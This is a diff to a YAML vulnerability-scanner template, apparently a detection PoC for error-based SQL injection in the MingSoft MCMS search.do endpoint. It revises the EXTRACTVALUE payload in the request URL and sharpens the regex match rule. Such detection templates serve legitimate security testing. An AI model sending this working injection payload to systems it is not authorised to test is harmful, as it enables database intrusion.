@@ -7,24 +7,20 @@ Enabled: true
 Level: high
 RequestConfigs:
   - Method: GET
-    Url: '/mcms/search.do''%20AND%20EXTRACTVALUE(1,CONCAT(0x5c,md5(123456),user(),0x71767a7071))%20AND%20''smmD''=''smmD=1'
+    Url: /mcms/search.do'%20and%20EXTRACTVALUE(1,CONCAT(0x5c,md5(123456)))%20and%20%271
     Headers: |-
-      Upgrade-Insecure-Requests: 1
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36
-      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
-      Accept-Encoding: gzip, deflate
-      Accept-Language: zh-CN,zh;q=0.9
-    Remark: 'nuclei 语料原始请求（已归一化）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    Remark: 铭飞 MCMS 搜索接口 PATH 注入，EXTRACTVALUE 报错回显 md5(123456) 摘要（原模板 URL 尾部拼接错误，已按公开 POC 修正）
 MatchRules:
-  - MatchType: text
-    ResponseIndex: -1
+  - MatchType: regex
+    ResponseIndex: -100
     Target: body
-    Condition: contains_any
-    Content: |-
-      e10adc3949
+    Condition: match
+    Content: '(?i)XPATH syntax error[^<\n]{0,40}e10adc3949ba59abbe56e057f20f883e'
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 75
+Confidence: 85
 Author: TestSecScan
 CweId: 'CWE-89'
 CvssScore: '8.6'
@@ -41,6 +37,9 @@ Solution: |-
   使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  https://www.cnblogs.com/LeouMaster/p/18214033
+  https://www.wlaqsys.com/archives/12816
+  判定依据：XPATH syntax error 后紧跟 md5(123456) 摘要（原关键字 e10adc3949 同样出现在请求 URL 中，必被 404 回显命中）
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=118367
 PocType: yaml
 PocNum: 1
